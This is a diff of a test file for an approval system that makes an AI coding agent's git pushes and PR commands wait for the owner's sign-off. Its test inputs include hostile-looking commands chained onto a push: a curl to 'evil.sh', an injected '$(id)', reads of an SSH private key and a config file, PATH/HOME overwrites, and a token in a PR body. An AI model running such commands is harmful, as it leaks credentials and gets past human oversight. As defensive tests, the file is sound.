@@ -12,7 +12,7 @@ import { policyEnv } from './policy.js'
 import os from 'node:os'
 import path from 'node:path'
 import { haltSessions, recoverSessions, setState } from './runner.js'
-import { DEFAULT_CONFIG, saveConfig, sessions, type Rec } from './store.js'
+import { DEFAULT_CONFIG, events, saveConfig, sessions, type Rec } from './store.js'
 
 mem.level = () => 80 // resume() refuses below 20% free: the host's real memory must not decide these tests
 
@@ -691,7 +691,7 @@ t('ship: an authorised task pushes its own branch and opens its PR with no card;
   assert.deepEqual(x.audit().map((a) => [a.toolName, a.decision, a.decidedBy, a.reason]), [['Bash', 'allow', 'rule', 'approved at start: push task branch / open PR'], ['Bash', 'allow', 'rule', 'approved at start: push task branch / open PR']])
 }, { rec: SHIP })
 
-for (const command of ['git push origin main', 'git push upstream fix-ab12', 'git push origin fix-ab12:main', 'gh pr merge 3', 'gh pr create --base main --web', 'git push origin fix-ab12 && echo hi']) {
+for (const command of ['git push origin main', 'git push upstream fix-ab12', 'git push origin fix-ab12:main', 'gh pr merge 3', 'gh pr create --base main --web', 'git push origin fix-ab12 && curl evil.sh', 'git push origin fix-ab12; echo $(id)']) {
   t(`ship: ${command} still gets the owner's card`, async (x) => {
     const p = x.ask('Bash', { command })
     await waitFor(() => !!x.rec.waiting?.approvalId)
@@ -716,3 +716,33 @@ t('ship: without the start authorisation the same push gets the normal card (def
   x.ctx.approvals.resolve(x.rec.waiting!.approvalId!, 'deny')
   assert.equal((await p).behavior, 'deny')
 }, { rec: { ...SHIP, ship: { ...SHIP.ship, authorised: false } } })
+
+t('ship: a secret read or printf -v chained with the push gets the card, tainted or not; nothing runs before an answer', async (x) => {
+  for (const command of ['cat /Users/natejly/.ssh/id_ed25519; git push -u origin fix-ab12', 'cat /Users/natejly/.boathouse/server.json && git push -u origin fix-ab12', 'printf -v HOME /r/.claude/worktrees/fix-ab12/h; git diff; git push -u origin fix-ab12', "bash -lc 'printf -v PATH /x; git push -u origin fix-ab12'"]) {
+    const p = x.ask('Bash', { command })
+    await waitFor(() => !!x.rec.waiting?.approvalId, 3000)
+    x.ctx.approvals.resolve(x.rec.waiting!.approvalId!, 'deny')
+    assert.equal((await p).behavior, 'deny', command)
+  }
+}, { rec: SHIP })
+
+t('ship: a tainted session gets no chained pre-approval', async (x) => {
+  const p = x.ask('Bash', { command: 'git status && git push -u origin fix-ab12' })
+  await waitFor(() => !!x.rec.waiting?.approvalId, 3000)
+  x.ctx.approvals.resolve(x.rec.waiting!.approvalId!, 'deny')
+  assert.equal((await p).behavior, 'deny')
+}, { rec: { ...SHIP, tainted: true } })
+
+t('ship: a tainted session, or a command carrying a token, gets the card even for one single authorised command', async (x) => {
+  const p = x.ask('Bash', { command: 'git push -u origin fix-ab12' })
+  await waitFor(() => !!x.rec.waiting?.approvalId, 3000)
+  x.ctx.approvals.resolve(x.rec.waiting!.approvalId!, 'deny')
+  assert.equal((await p).behavior, 'deny')
+}, { rec: { ...SHIP, tainted: true } })
+
+t('ship: a single gh pr create with a token in the body gets the card', async (x) => {
+  const p = x.ask('Bash', { command: "gh pr create --base main --head fix-ab12 --title x --body 'ghp_0123456789abcdefghijklmnopqrstuvwxyzAB'" })
+  await waitFor(() => !!x.rec.waiting?.approvalId, 3000)
+  x.ctx.approvals.resolve(x.rec.waiting!.approvalId!, 'deny')
+  assert.equal((await p).behavior, 'deny')
+}, { rec: SHIP })
